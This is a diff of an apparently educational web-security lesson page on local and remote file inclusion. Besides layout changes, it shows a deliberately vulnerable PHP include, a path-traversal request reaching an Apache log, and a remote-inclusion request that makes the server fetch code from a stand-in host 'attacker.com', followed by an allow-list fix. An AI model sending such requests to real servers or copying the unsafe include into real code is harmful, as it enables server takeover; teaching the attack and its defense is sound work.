@@ -32,9 +32,9 @@
 <link rel="apple-touch-icon" href="/icons/apple-touch-icon.png">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<!-- Webfonts load without blocking first paint; the --font-* fallback chains in styles.css carry the page until they arrive (or if they never do). -->
-<link rel="preload" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap" as="style" onload="this.onload=null;this.rel='stylesheet'">
-<noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap"></noscript>
+<!-- Webfonts load without blocking first paint. display=optional: a font that is not ready almost at once is skipped for that page view rather than swapped in mid-read, which moved text (CLS). Cached fonts are used on later pages. -->
+<link rel="preload" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=optional" as="style" onload="this.onload=null;this.rel='stylesheet'">
+<noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=optional"></noscript>
 <link rel="stylesheet" href="/styles.css">
 <script src="/ads.js" defer></script>
 <script type="application/ld+json">
@@ -119,48 +119,62 @@
   </div>
 </header>
 <main id="app" tabindex="-1">
-  <div class="reader-wrap static-reader"><div class="reader-main">
-    <nav class="reader-crumb" aria-label="Breadcrumb"><a href="https://kashsec.com/">KashSec Academy</a> · <a href="https://kashsec.com/lesson/">Learning paths</a> · <a href="https://kashsec.com/lesson/11-web-security/">Path 11 — Web Security &amp; Hacking</a> · Local &amp; Remote File Inclusion (LFI/RFI)</nav>
-    <div class="md" id="content"><article><h1>Local &amp; Remote File Inclusion (LFI/RFI)</h1>
+  <div class="reader-wrap static-lesson">
+    <aside class="sidebar" aria-label="Lessons in this path">
+      <div class="sb-head"><span>Path 11: Web Security &amp; Hacking</span></div>
+      <ol class="static-sb-list"><li><a href="/lesson/11-web-security/owasp-top-10.html">11.1 The OWASP Top 10</a></li><li><a href="/lesson/11-web-security/burp-setup.html">11.2 Burp Suite &amp; PortSwigger</a></li><li><a href="/lesson/11-web-security/web-recon.html">11.3 Web recon</a></li><li><a href="/lesson/11-web-security/path-traversal-basics.html">11.4 Path Traversal Basics</a></li><li><a href="/lesson/11-web-security/idor.html">11.5 Broken access &amp; IDOR</a></li><li><a href="/lesson/11-web-security/csrf-attacks.html">11.6 CSRF — Cross-Site Request Forgery</a></li><li><a href="/lesson/11-web-security/clickjacking.html">11.7 Clickjacking</a></li><li><a href="/lesson/11-web-security/xss.html">11.8 Cross-Site Scripting</a></li><li><a href="/lesson/11-web-security/web-security-headers-deep-dive.html">11.9 Web Security Headers: A Deep Dive</a></li><li><a href="/lesson/11-web-security/sqli.html">11.10 SQL Injection</a></li><li><a href="/lesson/11-web-security/business-logic-vulnerabilities.html">11.11 Business Logic Vulnerabilities</a></li><li><a href="/lesson/11-web-security/race-conditions-web.html">11.12 Race Conditions in Web Applications</a></li><li><a href="/lesson/11-web-security/cmd-and-upload.html">11.13 Command inj. &amp; uploads</a></li><li><a href="/lesson/11-web-security/xxe-injection.html">11.14 XXE — XML External Entity Injection</a></li><li><a href="/lesson/11-web-security/file-inclusion-lfi-rfi.html" aria-current="page">11.15 Local &amp; Remote File Inclusion (LFI/RFI)</a></li><li><a href="/lesson/11-web-security/deserialization-attacks.html">11.16 Insecure Deserialization</a></li><li><a href="/lesson/11-web-security/ssrf-and-auth.html">11.17 SSRF &amp; auth attacks</a></li><li><a href="/lesson/11-web-security/api-security-fundamentals.html">11.18 API Security Fundamentals</a></li><li><a href="/lesson/11-web-security/graphql-security-basics.html">11.19 GraphQL Security Basics</a></li><li><a href="/lesson/11-web-security/web-application-firewalls.html">11.20 Web Application Firewalls (WAFs)</a></li><li><a href="/lesson/11-web-security/secure-coding-for-web-devs.html">11.21 Secure Coding for Web Developers</a></li><li><a href="/lesson/11-web-security/web-roadmap.html">11.22 Your 90-day roadmap</a></li><li><a href="/lesson/11-web-security/burp-advanced-lab.html">11.23 Advanced Burp Suite Lab</a></li><li><a href="/lesson/11-web-security/jwt-advanced-lab.html">11.24 Advanced JWT Lab</a></li><li><a href="/lesson/11-web-security/ssrf-jwt-lab.html">11.25 SSRF &amp; JWT Lab</a></li><li><a href="/lesson/11-web-security/xss-practical-lab.html">11.26 XSS Practical Lab</a></li></ol>
+      <p class="static-sb-all"><a href="/lesson/">All paths</a></p>
+    </aside>
+    <div class="reader">
+      <div class="reader-nav-top">
+        <div class="reader-crumb"><a href="/lesson/11-web-security/"><span class="crumb-ico"><svg class="kico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M4 19.5A2.5 2.5 0 0 1 6.5 17H20V3H6.5A2.5 2.5 0 0 0 4 5.5z"/><path d="M6.5 17A2.5 2.5 0 0 0 4 19.5 2.5 2.5 0 0 0 6.5 22H20v-5"/></svg></span>Path 11: Web Security &amp; Hacking</a> &nbsp;·&nbsp; Sub-lesson 11.15 &nbsp;·&nbsp; <time datetime="2026-07-26">Updated Jul 26, 2026</time> &nbsp;·&nbsp; <span class="read-time">⏱ ~4 min read</span></div>
+        <div class="reader-actions" data-static-placeholder aria-hidden="true"><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="complete-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg><span>Mark complete</span></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="icon-btn" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24"></svg></button><button class="btn-ghost sm mobile-only" type="button" tabindex="-1" disabled><svg viewBox="0 0 24 24" width="15" height="15"></svg> Lessons</button></div>
+      </div>
+      <div class="lesson-track" aria-hidden="true">
+        <div class="lt-label"><span>Lesson 15 of 26</span><span class="lt-done">0 done</span></div>
+        <div class="lt-bar"><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg is-current"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span><span class="lt-seg"></span></div>
+      </div>
+      
+      <div class="md" id="content"><article><h1>Local &amp; Remote File Inclusion (LFI/RFI)</h1><nav class="toc" aria-label="On this page"><details><summary class="toc-title">On this page<span aria-hidden="true">⌄</span></summary><ul><li><a href="#what-file-inclusion-actually-is">What file inclusion actually is</a></li><li><a href="#lfi-local-file-inclusion">LFI: Local File Inclusion</a></li><li><a href="#rfi-remote-file-inclusion">RFI: Remote File Inclusion</a></li><li><a href="#why-this-connects-directly-to-command-injection">Why this connects directly to command injection</a></li><li><a href="#the-defense-allow-lists-not-blocklists">The defense: allow-lists, not blocklists</a></li></ul></details></nav><script>if(matchMedia("(min-width:901px)").matches)document.currentScript.previousElementSibling.firstElementChild.open=true</script>
 <p>The path-traversal lesson covered reading files outside an intended directory. This lesson covers a related but more dangerous variant, common specifically in dynamically-typed, file-including languages like PHP: getting the server to actually <em>execute</em> a file, not just read it.</p>
-<h2>What file inclusion actually is</h2>
+<h2 id="what-file-inclusion-actually-is">What file inclusion actually is</h2>
 <p>Some server-side languages support dynamically including and <em>executing</em> another file's code based on a variable:</p>
-<pre><code class="language-php">&lt;?php
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">php</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-php">&lt;?php
 $page = $_GET['page'];
 include($page . ".php");
 ?&gt;
-</code></pre>
+</code></pre></div>
 <p>This pattern — genuinely common in older PHP applications for building modular page templates — becomes exploitable the moment the <code>page</code> parameter isn't strictly validated against an allow-list.</p>
-<h2>LFI: Local File Inclusion</h2>
+<h2 id="lfi-local-file-inclusion">LFI: Local File Inclusion</h2>
 <p><strong>LFI</strong> exploits this pattern using the path-traversal technique from earlier in this path, but with a critical difference from plain path traversal: instead of just <em>reading</em> a file's raw content, the included file's code actually <em>executes</em>:</p>
-<pre><code>GET /index.php?page=../../../../var/log/apache2/access.log
-</code></pre>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">code</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code>GET /index.php?page=../../../../var/log/apache2/access.log
+</code></pre></div>
 <p>If an attacker can get attacker-controlled content into a file the server will subsequently include (even indirectly — log poisoning, planting PHP code inside a User-Agent header that later gets logged, then including that log file), the "included" content executes as genuine server-side PHP code, turning a file-read primitive into full code execution.</p>
-<h2>RFI: Remote File Inclusion</h2>
+<h2 id="rfi-remote-file-inclusion">RFI: Remote File Inclusion</h2>
 <p><strong>RFI</strong> is the more directly dangerous variant, where the include mechanism accepts a full URL rather than just a local path:</p>
-<pre><code>GET /index.php?page=http://attacker.com/malicious.txt
-</code></pre>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">code</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code>GET /index.php?page=http://attacker.com/malicious.txt
+</code></pre></div>
 <p>If the server fetches and executes this remote file directly, the attacker has achieved immediate, complete remote code execution with no local file-planting step required at all — genuinely one of the most severe outcomes possible from a single vulnerable parameter, though RFI is less common today since most modern PHP configurations disable remote file inclusion by default.</p>
-<h2>Why this connects directly to command injection</h2>
+<h2 id="why-this-connects-directly-to-command-injection">Why this connects directly to command injection</h2>
 <p>Recall the cmd-and-upload lesson's framing: file inclusion is "two paths to server takeover," and file inclusion is genuinely one of them — the end result (arbitrary code execution on the server) is functionally identical to a successful command injection, even though the specific mechanism getting there is completely different.</p>
-<h2>The defense: allow-lists, not blocklists</h2>
-<pre><code class="language-php">&lt;?php
+<h2 id="the-defense-allow-lists-not-blocklists">The defense: allow-lists, not blocklists</h2>
+<div class="code-win"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">php</span><button class="code-copy" type="button" tabindex="-1" aria-hidden="true">Copy</button></div><pre><code class="language-php">&lt;?php
 $allowed_pages = ['home', 'about', 'contact'];
 $page = $_GET['page'];
 if (in_array($page, $allowed_pages)) {
     include($page . ".php");
 }
 ?&gt;
-</code></pre>
+</code></pre></div>
 <p>Exactly mirroring the path-traversal lesson's core lesson: validating against a specific, known-good allow-list of legitimate values closes this vulnerability structurally, rather than trying to filter out every possible malicious path or URL pattern after the fact.</p>
 <p>Why is RFI generally considered more severe than LFI, even though both stem from the same underlying vulnerable code pattern?</p>
-<details><summary>Show answer</summary>LFI requires the attacker to first find a way to get their malicious code planted somewhere <em>on the server's own filesystem</em> before they can include and execute it — through a file upload, log poisoning, or another separate vulnerability — meaning LFI alone is often just one step in a longer exploitation chain. RFI, by contrast, lets the attacker directly specify a URL pointing to <em>their own, externally-hosted</em> malicious file, achieving code execution in a single request with no separate file-planting step required at all — the attacker doesn't need to find any other way onto the server first, they simply point the vulnerable include statement directly at content they already fully control. This is exactly why RFI represents a more immediately severe, single-step path to complete server compromise, even though modern server configurations increasingly disable the specific setting that makes RFI possible by default.</details><h2>Key terms</h2>
+<details><summary>Show answer</summary>LFI requires the attacker to first find a way to get their malicious code planted somewhere <em>on the server's own filesystem</em> before they can include and execute it — through a file upload, log poisoning, or another separate vulnerability — meaning LFI alone is often just one step in a longer exploitation chain. RFI, by contrast, lets the attacker directly specify a URL pointing to <em>their own, externally-hosted</em> malicious file, achieving code execution in a single request with no separate file-planting step required at all — the attacker doesn't need to find any other way onto the server first, they simply point the vulnerable include statement directly at content they already fully control. This is exactly why RFI represents a more immediately severe, single-step path to complete server compromise, even though modern server configurations increasingly disable the specific setting that makes RFI possible by default.</details><h2 id="key-terms">Key terms</h2>
 <ul>
 <li><strong>LFI (Local File Inclusion)</strong> — exploiting a dynamic include statement to execute a local file's content as server-side code.</li>
 <li><strong>RFI (Remote File Inclusion)</strong> — exploiting a dynamic include statement to execute code from an attacker-controlled remote URL.</li>
 <li><strong>Log poisoning</strong> — planting malicious code inside a log file (via a header or input that gets logged) so it can later be triggered through LFI.</li>
 </ul>
-<h2>Recap</h2>
+<h2 id="recap">Recap</h2>
 <ul>
 <li>File inclusion vulnerabilities turn a dynamic include statement into arbitrary code execution, a meaningfully more severe outcome than plain path traversal's file-read alone.</li>
 <li>LFI typically requires a separate step to plant malicious content on the server first; RFI allows direct execution of attacker-hosted remote code in a single request.</li>
@@ -168,7 +182,8 @@ if (in_array($page, $allowed_pages)) {
 </ul>
 <p><strong>Next up →</strong> <a href="/lesson/11-web-security/deserialization-attacks.html">Deserialization Attacks</a></p>
 <nav class="pager"><a href="/lesson/11-web-security/xxe-injection.html">← XXE — XML External Entity Injection</a><a href="/lesson/11-web-security/deserialization-attacks.html">Insecure Deserialization →</a></nav></article></div>
-  </div></div>
+    </div>
+  </div>
 </main>
 <footer class="footer">
   <div class="foot-top">
